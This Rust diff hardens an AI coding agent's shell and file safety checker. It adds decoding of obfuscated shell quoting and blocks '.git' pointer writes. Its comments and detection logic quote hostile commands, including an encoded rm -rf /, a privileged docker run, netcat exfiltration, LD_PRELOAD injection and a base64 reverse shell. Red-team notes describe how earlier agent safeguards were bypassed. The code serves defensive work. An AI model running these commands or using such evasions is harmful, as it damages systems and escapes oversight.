@@ -651,6 +651,24 @@ fn check_outbound_credential_value(value: &serde_json::Value, location: &str) ->
     }
 }
 
+/// Refuse file-mutation paths whose final component folds to `.git` (e.g. `.git`
+/// or `.GIT` on case-insensitive volumes), preventing tools from planting a
+/// `gitdir:` pointer file that redirects git config/hooks outside `.git/**` globs.
+fn reject_gitdir_pointer_write_path(path: &str) -> Result<()> {
+    let trimmed = path.replace('\\', "/");
+    let trimmed = trimmed.trim_end_matches('/');
+    if std::path::Path::new(trimmed)
+        .file_name()
+        .and_then(|n| n.to_str())
+        .is_some_and(|name| name.eq_ignore_ascii_case(".git"))
+    {
+        return Err(SelfwareError::Safety(SafetyError::BlockedPath {
+            path: path.to_string(),
+        }));
+    }
+    Ok(())
+}
+
 impl SafetyChecker {
     /// Create a safety checker with the given configuration
     pub fn new(config: &SafetyConfig) -> Self {
@@ -706,6 +724,9 @@ impl SafetyChecker {
                 // must not shadow the executed payload (e.g. file_edit content:"ok"
                 // alongside a credential in new_str).
                 if tool_name == "file_write" || tool_name == "file_edit" {
+                    if !file_path.is_empty() {
+                        reject_gitdir_pointer_write_path(file_path)?;
+                    }
                     let field = if tool_name == "file_edit" { "new_str" } else { "content" };
                     for content in mutation_content_candidates(&args, field) {
                         if !content.is_empty() {
@@ -1305,6 +1326,7 @@ impl SafetyChecker {
             "file_fim_edit" => {
                 let args: serde_json::Value = serde_json::from_str(&call.function.arguments)?;
                 if let Some(path) = args.get("path").and_then(|v| v.as_str()) {
+                    reject_gitdir_pointer_write_path(path)?;
                     self.check_path(path)?;
                 }
             }
@@ -1425,6 +1447,7 @@ impl SafetyChecker {
                     for edit in edits {
                         let path = edit.get("path").and_then(|v| v.as_str()).unwrap_or("");
                         if !path.is_empty() {
+                            reject_gitdir_pointer_write_path(path)?;
                             self.check_path(path)?;
                         }
                         for new_str in mutation_content_candidates(edit, "new_str") {
@@ -1481,6 +1504,7 @@ impl SafetyChecker {
                                     self.check_path(&old)?;
                                 }
                             } else {
+                                reject_gitdir_pointer_write_path(p)?;
                                 self.check_path(p)?;
                             }
                             old_path = None;
@@ -1491,6 +1515,9 @@ impl SafetyChecker {
                         {
                             let p = p.trim();
                             unquoted(p)?;
+                            if line.starts_with("copy to ") || line.starts_with("rename to ") {
+                                reject_gitdir_pointer_write_path(p)?;
+                            }
                             self.check_path(p)?;
                         }
                     }
@@ -1875,6 +1902,22 @@ impl SafetyChecker {
     }
 
     fn check_shell_command_from(&self, cmd: &str, base: &std::path::Path) -> Result<()> {
+        // Decode bash line continuations (`\<newline>`), ANSI-C `$'...'`, and
+        // locale `$"..."` quotes UP FRONT so EVERY downstream gate (dangerous
+        // patterns, payloads, curl -u, eval, base64/hex/encoded exec, docker
+        // run, netcat, env injection, git push, redirects, tee, path operands)
+        // inspects the decoded command as well as the raw command.
+        let (stripped_for_dollar, _) = strip_non_shell_heredoc_bodies(cmd);
+        let dollar_decoded =
+            decode_shell_dollar_quotes(stripped_for_dollar.as_ref()).map_err(|reason| {
+                SelfwareError::Safety(SafetyError::DangerousCommandPattern {
+                    description: format!(
+                        "Invalid or undecodable ANSI-C / locale shell quoting: {reason}"
+                    ),
+                })
+            })?;
+        let has_dollar_decoded = dollar_decoded.as_ref() != stripped_for_dollar.as_ref();
+
         let normalized = normalize_shell_command(cmd);
         let dequoted = dequote_and_lowercase(&normalized);
         // Quote-masked scaffold: quoted segments stay as opaque placeholders,
@@ -1888,9 +1931,43 @@ impl SafetyChecker {
         // solely for pattern matching — the command that runs is untouched.
         let masked_ifs = expand_ifs_for_matching(&masked);
 
-        // SECURITY: Check for dangerous patterns (against the masked form).
+        let decoded_normalized =
+            has_dollar_decoded.then(|| normalize_shell_command(&dollar_decoded));
+        let decoded_dequoted = decoded_normalized.as_deref().map(dequote_and_lowercase);
+        let decoded_masked =
+            has_dollar_decoded.then(|| normalize_shell_command_masked(&dollar_decoded));
+        let decoded_masked_ifs = decoded_masked.as_deref().map(expand_ifs_for_matching);
+        // Decoded `$'...'` / `$"..."` words are emitted as `'word'`; unmask
+        // whitespace-free single-quoted word tokens (`'rm'`, `'-rf'`) before
+        // running `DANGEROUS_COMMAND_PATTERNS` so `$'\x72\x6d' -rf /` cannot
+        // hide behind the prose mask while multi-word quoted prose stays masked.
+        let decoded_unquoted_words_masked = has_dollar_decoded.then(|| {
+            let unquoted = unquote_single_word_literals(&dollar_decoded);
+            normalize_shell_command_masked(&unquoted)
+        });
+        let decoded_unquoted_words_ifs = decoded_unquoted_words_masked
+            .as_deref()
+            .map(expand_ifs_for_matching);
+
+        // SECURITY: Check for dangerous patterns (against the masked form,
+        // plus decoded forms when ANSI-C / locale / line-continuation decoding
+        // changed the command).
         for (pattern, description) in DANGEROUS_COMMAND_PATTERNS.iter() {
-            if pattern.is_match(&masked) || pattern.is_match(&masked_ifs) {
+            if pattern.is_match(&masked)
+                || pattern.is_match(&masked_ifs)
+                || decoded_masked
+                    .as_deref()
+                    .is_some_and(|m| pattern.is_match(m))
+                || decoded_masked_ifs
+                    .as_deref()
+                    .is_some_and(|m| pattern.is_match(m))
+                || decoded_unquoted_words_masked
+                    .as_deref()
+                    .is_some_and(|m| pattern.is_match(m))
+                || decoded_unquoted_words_ifs
+                    .as_deref()
+                    .is_some_and(|m| pattern.is_match(m))
+            {
                 return Err(SelfwareError::Safety(
                     SafetyError::DangerousCommandPattern {
                         description: (*description).to_string(),
@@ -1899,10 +1976,22 @@ impl SafetyChecker {
             }
         }
 
+        // All quote-restored and dequoted views (raw + decoded) for gates that
+        // inspect command words and quoted payloads.
+        let mut all_forms: Vec<&str> = Vec::with_capacity(4);
+        all_forms.push(&normalized);
+        all_forms.push(&dequoted);
+        if let Some(dn) = decoded_normalized.as_deref() {
+            all_forms.push(dn);
+        }
+        if let Some(dd) = decoded_dequoted.as_deref() {
+            all_forms.push(dd);
+        }
+
         // Payload patterns inspect QUOTED content (python -c '…', eval "…"),
         // so they match the quote-restored and dequoted forms instead.
         for (pattern, description) in PAYLOAD_COMMAND_PATTERNS.iter() {
-            if pattern.is_match(&normalized) || pattern.is_match(&dequoted) {
+            if all_forms.iter().any(|f| pattern.is_match(f)) {
                 return Err(SelfwareError::Safety(
                     SafetyError::DangerousCommandPattern {
                         description: (*description).to_string(),
@@ -1919,34 +2008,36 @@ impl SafetyChecker {
         // checked, so expansion can only add refusals — whatever fires on
         // the literal form fires on the indirect form (rule-5 sweep: this
         // covers the destructive-command, exfil, and netcat rules alike).
-        let expanded_cmd = expand_command_word_vars(cmd);
-        let expanded_forms = if expanded_cmd != cmd {
-            let exp_masked = normalize_shell_command_masked(&expanded_cmd);
-            let exp_masked_ifs = expand_ifs_for_matching(&exp_masked);
-            for (pattern, description) in DANGEROUS_COMMAND_PATTERNS.iter() {
-                if pattern.is_match(&exp_masked) || pattern.is_match(&exp_masked_ifs) {
-                    return Err(SelfwareError::Safety(
-                        SafetyError::DangerousCommandPattern {
-                            description: (*description).to_string(),
-                        },
-                    ));
+        let mut expanded_forms: Vec<String> = Vec::new();
+        for src in std::iter::once(cmd).chain(has_dollar_decoded.then_some(dollar_decoded.as_ref()))
+        {
+            let expanded_cmd = expand_command_word_vars(src);
+            if expanded_cmd != src {
+                let exp_masked = normalize_shell_command_masked(&expanded_cmd);
+                let exp_masked_ifs = expand_ifs_for_matching(&exp_masked);
+                for (pattern, description) in DANGEROUS_COMMAND_PATTERNS.iter() {
+                    if pattern.is_match(&exp_masked) || pattern.is_match(&exp_masked_ifs) {
+                        return Err(SelfwareError::Safety(
+                            SafetyError::DangerousCommandPattern {
+                                description: (*description).to_string(),
+                            },
+                        ));
+                    }
                 }
-            }
-            let exp_normalized = normalize_shell_command(&expanded_cmd);
-            let exp_dequoted = dequote_and_lowercase(&exp_normalized);
-            for (pattern, description) in PAYLOAD_COMMAND_PATTERNS.iter() {
-                if pattern.is_match(&exp_normalized) || pattern.is_match(&exp_dequoted) {
-                    return Err(SelfwareError::Safety(
-                        SafetyError::DangerousCommandPattern {
-                            description: (*description).to_string(),
-                        },
-                    ));
+                let exp_normalized = normalize_shell_command(&expanded_cmd);
+                let exp_dequoted = dequote_and_lowercase(&exp_normalized);
+                for (pattern, description) in PAYLOAD_COMMAND_PATTERNS.iter() {
+                    if pattern.is_match(&exp_normalized) || pattern.is_match(&exp_dequoted) {
+                        return Err(SelfwareError::Safety(
+                            SafetyError::DangerousCommandPattern {
+                                description: (*description).to_string(),
+                            },
+                        ));
+                    }
                 }
+                expanded_forms.push(exp_normalized);
             }
-            Some(exp_normalized)
-        } else {
-            None
-        };
+        }
 
         // curl/wget `-u user:password` with a LITERAL password (red-team:
         // `curl -u user:bbp_… https://api.bitbucket.org/2.0/user`). The
@@ -1957,7 +2048,7 @@ impl SafetyChecker {
             Regex::new(r#"(?i)(curl|wget)\s+[^|\n]*-u\s+['"]?[^\s'":]+:([^\s'"]+)"#)
                 .expect("Invalid regex")
         });
-        for form in [&normalized, &dequoted] {
+        for form in &all_forms {
             for cap in CURL_USER_PW.captures_iter(form) {
                 let pw = &cap[2];
                 // `$VAR` / `${VAR}` are references, but `$(...)` is a command
@@ -1993,7 +2084,7 @@ impl SafetyChecker {
         // eval with command substitution: allowed for a small set of
         // known-safe shell-integration programs (`eval $(ssh-agent)`,
         // `eval "$(direnv hook bash)"`), blocked otherwise.
-        if eval_substitution_is_blocked(&normalized) || eval_substitution_is_blocked(&dequoted) {
+        if all_forms.iter().any(|f| eval_substitution_is_blocked(f)) {
             return Err(SelfwareError::Safety(
                 SafetyError::DangerousCommandPattern {
                     description: "eval with command substitution".to_string(),
@@ -2002,7 +2093,7 @@ impl SafetyChecker {
         }
 
         // Check for base64-encoded command execution
-        if BASE64_EXEC_PATTERN.is_match(&normalized) || BASE64_EXEC_PATTERN.is_match(&dequoted) {
+        if all_forms.iter().any(|f| BASE64_EXEC_PATTERN.is_match(f)) {
             return Err(SelfwareError::Safety(SafetyError::BlockedBase64Command));
         }
 
@@ -2010,23 +2101,25 @@ impl SafetyChecker {
         // 'base64').b64decode(...))"`, JS `eval(atob(...))`. The pipe-based
         // pattern above cannot see these: nothing pipes to a shell (red-team
         // finding: base64 reverse shell via process_start).
-        if (dequoted.contains("b64decode") || dequoted.contains("atob("))
-            && (dequoted.contains("exec(")
-                || dequoted.contains("eval(")
-                || dequoted.contains("subprocess")
-                || dequoted.contains("os.system")
-                || dequoted.contains("popen"))
-        {
-            return Err(SelfwareError::Safety(SafetyError::BlockedBase64Command));
+        for dq in std::iter::once(dequoted.as_str()).chain(decoded_dequoted.as_deref()) {
+            if (dq.contains("b64decode") || dq.contains("atob("))
+                && (dq.contains("exec(")
+                    || dq.contains("eval(")
+                    || dq.contains("subprocess")
+                    || dq.contains("os.system")
+                    || dq.contains("popen"))
+            {
+                return Err(SelfwareError::Safety(SafetyError::BlockedBase64Command));
+            }
         }
 
         // Check for hex-encoded command execution
-        if HEX_EXEC_PATTERN.is_match(&normalized) || HEX_EXEC_PATTERN.is_match(&dequoted) {
+        if all_forms.iter().any(|f| HEX_EXEC_PATTERN.is_match(f)) {
             return Err(SelfwareError::Safety(SafetyError::BlockedHexCommand));
         }
 
         // Check for other encoding/obfuscation
-        if ENCODED_EXEC_PATTERN.is_match(&normalized) || ENCODED_EXEC_PATTERN.is_match(&dequoted) {
+        if all_forms.iter().any(|f| ENCODED_EXEC_PATTERN.is_match(f)) {
             return Err(SelfwareError::Safety(SafetyError::BlockedEncodedCommand));
         }
 
@@ -2034,19 +2127,41 @@ impl SafetyChecker {
         // the container_run TOOL's volume checks entirely (red-team wave-2
         // finding). Extract bind-mount specs and run them through the same
         // check_volume_mount gate; --privileged is never agent-legitimate.
-        if normalized.contains("docker run")
-            || normalized.contains("podman run")
-            || normalized.contains("nerdctl run")
+        // Also inspect decoded normalized/dequoted forms when ANSI-C / locale /
+        // line-continuation decoding changed the command (e.g.
+        // `docker $'\x72\x75\x6e' --privileged alpine`).
+        // Preserve original filesystem case when extracting bind-mount specs so
+        // in-workspace mounts under mixed-case paths on case-sensitive Linux
+        // filesystems match `self.working_dir`, while still inspecting decoded
+        // ANSI-C / locale / line-continuation forms (e.g.
+        // `docker $'\x72\x75\x6e' --privileged alpine`).
+        let decoded_case_unquoted =
+            has_dollar_decoded.then(|| unquote_single_word_literals(&dollar_decoded));
+        for container_form in std::iter::once(cmd)
+            .chain(has_dollar_decoded.then_some(dollar_decoded.as_ref()))
+            .chain(decoded_case_unquoted.as_deref())
         {
-            if normalized.contains("--privileged") {
-                return Err(SelfwareError::Safety(
-                    SafetyError::DangerousCommandPattern {
-                        description: "container run with --privileged".to_string(),
-                    },
-                ));
-            }
-            for spec in extract_shell_volume_specs(&normalized) {
-                self.check_volume_mount(&spec)?;
+            let form_lower = normalize_shell_command(container_form);
+            let form_dequoted_lower = dequote_and_lowercase(&form_lower);
+            if form_lower.contains("docker run")
+                || form_lower.contains("podman run")
+                || form_lower.contains("nerdctl run")
+                || form_dequoted_lower.contains("docker run")
+                || form_dequoted_lower.contains("podman run")
+                || form_dequoted_lower.contains("nerdctl run")
+            {
+                if form_lower.contains("--privileged")
+                    || form_dequoted_lower.contains("--privileged")
+                {
+                    return Err(SelfwareError::Safety(
+                        SafetyError::DangerousCommandPattern {
+                            description: "container run with --privileged".to_string(),
+                        },
+                    ));
+                }
+                for spec in extract_shell_volume_specs(container_form) {
+                    self.check_volume_mount(&spec)?;
+                }
             }
         }
 
@@ -2058,8 +2173,12 @@ impl SafetyChecker {
         // Bare `nc host port` connect probes stay allowed (corpus-triaged:
         // OS permissions are the control there); the data-carrying forms —
         // piped stdin (pattern table) and the `-q` one-shot — are the exfil
-        // class. Also scanned on the variable-expanded form above.
-        for form in std::iter::once(&normalized).chain(expanded_forms.iter()) {
+        // class. Also scanned on decoded and variable-expanded forms above.
+        for form in std::iter::once(normalized.as_str())
+            .chain(decoded_normalized.as_deref())
+            .chain(decoded_dequoted.as_deref())
+            .chain(expanded_forms.iter().map(String::as_str))
+        {
             for segment in split_shell_pipeline(form) {
                 if let Some(host) = netcat_oneshot_remote_host(segment) {
                     return Err(SelfwareError::Safety(
@@ -2073,16 +2192,45 @@ impl SafetyChecker {
             }
         }
 
+        if has_dollar_decoded {
+            for segment in split_shell_pipeline_with_newlines(&dollar_decoded) {
+                let tokens = split_shell_tokens_fallback(segment);
+                if tokens.is_empty() {
+                    continue;
+                }
+                let Some(cmd_pos) = command_word_index(&tokens) else {
+                    continue;
+                };
+                for tok in &tokens[..cmd_pos] {
+                    if is_denied_env_assignment_token(tok) {
+                        return Err(SelfwareError::Safety(SafetyError::BlockedEnvInjection));
+                    }
+                }
+                if let Some(cmd_tok) = tokens.get(cmd_pos) {
+                    if matches!(
+                        command_basename(cmd_tok),
+                        "env" | "export" | "readonly" | "declare" | "typeset"
+                    ) {
+                        for arg in &tokens[cmd_pos + 1..] {
+                            if is_denied_env_assignment_token(arg) {
+                                return Err(SelfwareError::Safety(
+                                    SafetyError::BlockedEnvInjection,
+                                ));
+                            }
+                        }
+                    }
+                }
+            }
+        }
+
         // denied_paths must also guard shell output redirects: without this,
         // `echo x > denied_file` bypasses the file-tool path checks entirely
-        // (P1-8). Parse `>`/`>>` targets from the RAW command (preserving
-        // case and quoting) and match them against the deny globs.
+        // (P1-8). Parse `>`/`>>` targets (after ANSI-C `$'...'` / `$"..."`
+        // normalization) and match them against the deny globs.
         for target in shell_output_redirect_targets(cmd) {
-            if let Some(pattern) = redirect_target_matches_denied(
-                &target,
-                &self.working_dir,
-                &self.config.denied_paths,
-            ) {
+            if let Some(pattern) =
+                write_target_matches_denied(&target, base, &self.config.denied_paths)
+            {
                 return Err(SelfwareError::Safety(SafetyError::PathDeniedPattern {
                     pattern,
                 }));
@@ -2095,11 +2243,9 @@ impl SafetyChecker {
         // Extract their file targets from every pipeline segment and run
         // them through the same denied-path matching as redirects.
         for target in shell_tee_write_targets(cmd) {
-            if let Some(pattern) = redirect_target_matches_denied(
-                &target,
-                &self.working_dir,
-                &self.config.denied_paths,
-            ) {
+            if let Some(pattern) =
+                write_target_matches_denied(&target, base, &self.config.denied_paths)
+            {
                 return Err(SelfwareError::Safety(SafetyError::PathDeniedPattern {
                     pattern,
                 }));
@@ -2242,9 +2388,11 @@ impl SafetyChecker {
         // `VAR=value` (`read LD_PRELOAD <<< '/lib/u.so'`). Here-string
         // operands are data, not paths, so the assignment itself must be
         // what refuses — same DENIED_ENV_VARS list as the forms above.
-        for part in split_shell_pipeline(&normalized) {
-            if read_assigns_denied_env_var(part) {
-                return Err(SelfwareError::Safety(SafetyError::BlockedEnvInjection));
+        for form in std::iter::once(normalized.as_str()).chain(decoded_normalized.as_deref()) {
+            for part in split_shell_pipeline(form) {
+                if read_assigns_denied_env_var(part) {
+                    return Err(SelfwareError::Safety(SafetyError::BlockedEnvInjection));
+                }
             }
         }
 
@@ -2341,21 +2489,28 @@ impl SafetyChecker {
         // comment for what this does and doesn't catch). Split on pipeline
         // boundaries (not just `;`/`&&`/`||`) so `… | git push origin main`
         // still sees git as the segment's command word.
-        for part in split_shell_pipeline(&normalized) {
-            if let Some(branch) =
-                git_push_protected_branch_target(part.trim(), &self.config.protected_branches)
-            {
-                return Err(SelfwareError::Safety(
-                    SafetyError::BlockedProtectedBranchPush {
-                        branch,
-                        protected: self.config.protected_branches.clone(),
-                    },
-                ));
+        for form in std::iter::once(normalized.as_str()).chain(decoded_normalized.as_deref()) {
+            for part in split_shell_pipeline(form) {
+                if let Some(branch) =
+                    git_push_protected_branch_target(part.trim(), &self.config.protected_branches)
+                {
+                    return Err(SelfwareError::Safety(
+                        SafetyError::BlockedProtectedBranchPush {
+                            branch,
+                            protected: self.config.protected_branches.clone(),
+                        },
+                    ));
+                }
             }
         }
 
         for subcmd in extract_command_substitutions(cmd) {
             self.check_shell_command_from(&subcmd, base)?;
+        }
+        if dollar_decoded.as_ref() != stripped_for_dollar.as_ref() {
+            for subcmd in extract_command_substitutions(&dollar_decoded) {
+                self.check_shell_command_from(&subcmd, base)?;
+            }
         }
 
         Ok(())
@@ -2413,7 +2568,14 @@ impl SafetyChecker {
     /// `host:path` operands are not extracted.
     fn check_shell_command_paths(&self, cmd: &str, base: &std::path::Path) -> Result<()> {
         let (stripped_cmd, heredoc_bodies) = strip_non_shell_heredoc_bodies(cmd);
-        let cmd = stripped_cmd.as_ref();
+        let decoded_cmd = decode_shell_dollar_quotes(stripped_cmd.as_ref()).map_err(|reason| {
+            SelfwareError::Safety(SafetyError::DangerousCommandPattern {
+                description: format!(
+                    "Invalid or undecodable ANSI-C / locale shell quoting: {reason}"
+                ),
+            })
+        })?;
+        let cmd = decoded_cmd.as_ref();
         let mut cwd = base.to_path_buf();
         for body in &heredoc_bodies {
             if body.contains(":_authToken") {
@@ -2435,9 +2597,10 @@ impl SafetyChecker {
             })
             .collect();
         for (segment, subshell) in segments {
-            let Some(tokens) = shlex::split(segment) else {
+            let tokens = split_shell_tokens_fallback(segment);
+            if tokens.is_empty() {
                 continue;
-            };
+            }
             let Some(cmd_idx) = command_word_index(&tokens) else {
                 continue;
             };
@@ -2453,7 +2616,7 @@ impl SafetyChecker {
                     if let Some(nested_cmd) = extract_nested_shell_command(&tokens, c_pos) {
                         self.check_shell_command_from(&nested_cmd, &cwd)?;
                         for target in shell_output_redirect_targets(&nested_cmd) {
-                            if let Some(pattern) = redirect_target_matches_denied(
+                            if let Some(pattern) = write_target_matches_denied(
                                 &target,
                                 &cwd,
                                 &self.config.denied_paths,
@@ -2464,7 +2627,7 @@ impl SafetyChecker {
                             }
                         }
                         for target in shell_tee_write_targets(&nested_cmd) {
-                            if let Some(pattern) = redirect_target_matches_denied(
+                            if let Some(pattern) = write_target_matches_denied(
                                 &target,
                                 &cwd,
                                 &self.config.denied_paths,
@@ -2482,7 +2645,7 @@ impl SafetyChecker {
                 self.check_shell_command_from(&nested_cmd, &cwd)?;
                 for target in shell_output_redirect_targets(&nested_cmd) {
                     if let Some(pattern) =
-                        redirect_target_matches_denied(&target, &cwd, &self.config.denied_paths)
+                        write_target_matches_denied(&target, &cwd, &self.config.denied_paths)
                     {
                         return Err(SelfwareError::Safety(SafetyError::PathDeniedPattern {
                             pattern,
@@ -2491,7 +2654,7 @@ impl SafetyChecker {
                 }
                 for target in shell_tee_write_targets(&nested_cmd) {
                     if let Some(pattern) =
-                        redirect_target_matches_denied(&target, &cwd, &self.config.denied_paths)
+                        write_target_matches_denied(&target, &cwd, &self.config.denied_paths)
                     {
                         return Err(SelfwareError::Safety(SafetyError::PathDeniedPattern {
                             pattern,
@@ -2517,16 +2680,26 @@ impl SafetyChecker {
             // by `yolo::headless_read_shell_guard_pass`, and the YOLO floor's
             // reader heuristics use the shared list (0.9.5 review, M5).
             let is_file_verb = FILE_TARGET_VERBS.contains(&verb);
+            let is_write_file_verb = WRITE_FILE_TARGET_VERBS.contains(&verb);
+            let file_verb_mode = if verb == "mkdir" {
+                ShellPathMode::DirCreate
+            } else if is_write_file_verb {
+                ShellPathMode::Write
+            } else {
+                ShellPathMode::Read
+            };
             let mut chmod_mode_seen = false;
             let mut flags_done = false;
-            // What to do with the token after a redirect operator: `>`
-            // targets belong to the redirect guard (skip), `<` targets are
-            // reads we must check (take), `<<` heredoc delimiters are not
-            // paths (skip).
+            // What to do with the token after a redirect or output-path flag:
+            // `>` targets belong to the redirect guard (skip), `<` targets are
+            // reads we must check (take), `curl -o` / `wget -O` targets are
+            // writes we must check (take-write), `<<` heredoc delimiters are
+            // not paths (skip).
             enum Redirect {
                 None,
                 Skip,
                 Take,
+                TakeWrite,
             }
             let mut pending = Redirect::None;
             for (i, tok) in tokens.iter().enumerate() {
@@ -2540,7 +2713,14 @@ impl SafetyChecker {
                     }
                     Redirect::Take => {
                         pending = Redirect::None;
-                        self.check_shell_path_candidate(tok, &cwd)?;
+                        self.check_shell_path_candidate(tok, &cwd, ShellPathMode::Read)?;
+                        continue;
+                    }
+                    Redirect::TakeWrite => {
+                        pending = Redirect::None;
+                        if tok != "-" {
+                            self.check_shell_path_candidate(tok, &cwd, ShellPathMode::Write)?;
+                        }
                         continue;
                     }
                     Redirect::None => {}
@@ -2562,7 +2742,7 @@ impl SafetyChecker {
                     if rest.is_empty() {
                         pending = Redirect::Take;
                     } else {
-                        self.check_shell_path_candidate(rest, &cwd)?;
+                        self.check_shell_path_candidate(rest, &cwd, ShellPathMode::Read)?;
                     }
                     continue;
                 }
@@ -2600,10 +2780,34 @@ impl SafetyChecker {
                 // `git diff HEAD -- .env` / `git log -p -- .env`: pathspecs
                 // after `--` are paths git prints the contents of.
                 if flags_done && verb == "git" {
-                    self.check_shell_path_candidate(tok, &cwd)?;
+                    self.check_shell_path_candidate(tok, &cwd, ShellPathMode::Read)?;
                     continue;
                 }
                 if !flags_done && tok.starts_with('-') && tok.len() > 1 {
+                    if verb == "curl" {
+                        if matches!(tok.as_str(), "-o" | "--output") {
+                            pending = Redirect::TakeWrite;
+                            continue;
+                        }
+                        if let Some(glued) = tok.strip_prefix("-o") {
+                            if !glued.is_empty() && glued != "-" {
+                                self.check_shell_path_candidate(glued, &cwd, ShellPathMode::Write)?;
+                            }
+                            continue;
+                        }
+                    }
+                    if verb == "wget" {
+                        if matches!(tok.as_str(), "-O" | "--output-document") {
+                            pending = Redirect::TakeWrite;
+                            continue;
+                        }
+                        if let Some(glued) = tok.strip_prefix("-O") {
+                            if !glued.is_empty() && glued != "-" {
+                                self.check_shell_path_candidate(glued, &cwd, ShellPathMode::Write)?;
+                            }
+                            continue;
+                        }
+                    }
                     if let Some((flag, val)) = tok.split_once('=') {
                         let trimmed_val = val.trim_matches(|c| c == '\'' || c == '"');
                         if !trimmed_val.is_empty() {
@@ -2613,6 +2817,7 @@ impl SafetyChecker {
                                 "target-directory"
                                     | "directory"
                                     | "output"
+                                    | "output-document"
                                     | "file"
                                     | "path"
                                     | "prefix"
@@ -2628,7 +2833,18 @@ impl SafetyChecker {
                                 || trimmed_val.starts_with("../")
                                 || trimmed_val.starts_with('~');
                             if is_path_flag || looks_like_path {
-                                self.check_shell_path_candidate(trimmed_val, &cwd)?;
+                                let flag_mode = if is_write_file_verb
+                                    || matches!(
+                                        flag_clean,
+                                        "output" | "output-document" | "target-directory"
+                                    ) {
+                                    ShellPathMode::Write
+                                } else if verb == "mkdir" {
+                                    ShellPathMode::DirCreate
+                                } else {
+                                    ShellPathMode::Read
+                                };
+                                self.check_shell_path_candidate(trimmed_val, &cwd, flag_mode)?;
                             }
                         }
                     }
@@ -2642,15 +2858,16 @@ impl SafetyChecker {
                 // filesystem paths and stay out of scope, as before.
                 if let Some(dir) = go_package_pattern_dir(verb, tok) {
                     if looks_like_explicit_path(tok) {
-                        self.check_shell_path_candidate(dir, &cwd)?;
+                        self.check_shell_path_candidate(dir, &cwd, ShellPathMode::Read)?;
                     }
                     continue;
                 }
                 if is_file_verb {
                     if verb == "dd" {
-                        if let Some(v) = tok.strip_prefix("if=").or_else(|| tok.strip_prefix("of="))
-                        {
-                            self.check_shell_path_candidate(v, &cwd)?;
+                        if let Some(v) = tok.strip_prefix("if=") {
+                            self.check_shell_path_candidate(v, &cwd, ShellPathMode::Read)?;
+                        } else if let Some(v) = tok.strip_prefix("of=") {
+                            self.check_shell_path_candidate(v, &cwd, ShellPathMode::Write)?;
                         }
                         continue; // bs=/count=/… operands are not paths
                     }
@@ -2669,11 +2886,11 @@ impl SafetyChecker {
                     {
                         continue;
                     }
-                    self.check_shell_path_candidate(tok, &cwd)?;
+                    self.check_shell_path_candidate(tok, &cwd, file_verb_mode)?;
                     continue;
                 }
                 if looks_like_explicit_path(tok) {
-                    self.check_shell_path_candidate(tok, &cwd)?;
+                    self.check_shell_path_candidate(tok, &cwd, ShellPathMode::Read)?;
                 }
             }
             if !subshell && matches!(verb, "cd" | "pushd") {
@@ -2702,7 +2919,12 @@ impl SafetyChecker {
     /// `secrets`, …) even when the path would otherwise fail the
     /// allow-list check that runs before the deny-glob pass inside
     /// `PathValidator::validate`.
-    fn check_shell_path_candidate(&self, candidate: &str, base: &std::path::Path) -> Result<()> {
+    fn check_shell_path_candidate(
+        &self,
+        candidate: &str,
+        base: &std::path::Path,
+        mode: ShellPathMode,
+    ) -> Result<()> {
         let expanded = expand_home_token(candidate);
         {
             let forms: &[&str] = match expanded.as_deref() {
@@ -2710,9 +2932,15 @@ impl SafetyChecker {
                 _ => &[candidate],
             };
             for form in forms {
-                if let Some(pattern) =
-                    redirect_target_matches_denied(form, base, &self.config.denied_paths)
-                {
+                let matched = match mode {
+                    ShellPathMode::Write => {
+                        write_target_matches_denied(form, base, &self.config.denied_paths)
+                    }
+                    ShellPathMode::Read | ShellPathMode::DirCreate => {
+                        redirect_target_matches_denied(form, base, &self.config.denied_paths)
+                    }
+                };
+                if let Some(pattern) = matched {
                     return Err(SelfwareError::Safety(SafetyError::PathDeniedPattern {
                         pattern,
                     }));
@@ -2739,6 +2967,10 @@ impl SafetyChecker {
             } else {
                 base.join(&expanded).to_string_lossy().into_owned()
             };
+        let validate_path = |p: &str| match mode {
+            ShellPathMode::DirCreate => self.check_path_for_dir_create(p),
+            ShellPathMode::Read | ShellPathMode::Write => self.check_path(p),
+        };
         // If `base` is a subdirectory and `expanded` uses `..` traversal to
         // reference a path that does not exist on disk (`cat ../package.json`
         // with `cwd: "./app"`), also validate `expanded` directly so synthetic
@@ -2749,7 +2981,7 @@ impl SafetyChecker {
                 .any(|c| matches!(c, std::path::Component::ParentDir))
             && !std::path::Path::new(&resolved).exists()
         {
-            self.check_path(&expanded).map_err(|err| match err {
+            validate_path(&expanded).map_err(|err| match err {
                 SelfwareError::Safety(SafetyError::PathNotAllowed { .. }) => {
                     SelfwareError::Safety(SafetyError::PathNotAllowed {
                         path: candidate.to_string(),
@@ -2761,7 +2993,7 @@ impl SafetyChecker {
         // Report the path as the command wrote it: check_path canonicalizes,
         // so a refused `/opt/homebrew/bin` surfaced as its resolved Cellar
         // path, which the operator never typed (UX field test, 0.9.0).
-        self.check_path(&resolved).map_err(|err| match err {
+        validate_path(&resolved).map_err(|err| match err {
             SelfwareError::Safety(SafetyError::PathNotAllowed { .. }) => {
                 SelfwareError::Safety(SafetyError::PathNotAllowed {
                     path: candidate.to_string(),
@@ -3833,71 +4065,147 @@ impl SafetyChecker {
     /// Check a container volume mount
     fn check_volume_mount(&self, mount: &str) -> Result<()> {
         let host_path = mount.split(':').next().unwrap_or("");
-        self.check_volume_host_path(mount, host_path)?;
-        // The host side is judged by where it lands as well as by how it is
-        // spelled: the runtime follows a symlink in the bind source, so
-        // `<workspace>/data -> /` is the root mount the list refuses. A path
-        // that lands inside the workspace is workspace content however it is
-        // spelled and stays legal (same exemption as below).
-        let resolved = resolve_volume_host_path(host_path, &self.working_dir);
-        if resolved != host_path && !self.host_path_in_workspace(&resolved) {
-            self.check_volume_host_path(mount, &resolved)?;
+        self.check_volume_host_path(mount, host_path, false)?;
+        // Always judge the resolved path as well, even when canonicalization
+        // keeps the caller's spelling on case-preserving APFS/NTFS volumes or
+        // resolves to a symlinked credential directory inside the workspace.
+        let mut spelled = host_path.trim().replace('\\', "/").to_ascii_lowercase();
+        while spelled.contains("//") {
+            spelled = spelled.replace("//", "/");
         }
+        let spelled_is_tmp = spelled.trim_end_matches('/') == "/tmp";
+        let resolved = resolve_volume_host_path(host_path, &self.working_dir);
+        self.check_volume_host_path(mount, &resolved, spelled_is_tmp)?;
         Ok(())
     }
 
-    fn check_volume_host_path(&self, mount: &str, host_path: &str) -> Result<()> {
-        let dangerous_mounts = [
-            "/", "/etc", "/boot", "/usr", "/var", "/root", "/sys", "/proc", "/lib", "/lib64",
-            "/opt", "/run", "/dev",
-            // Whole home tree — every user's credentials ride along (red-team
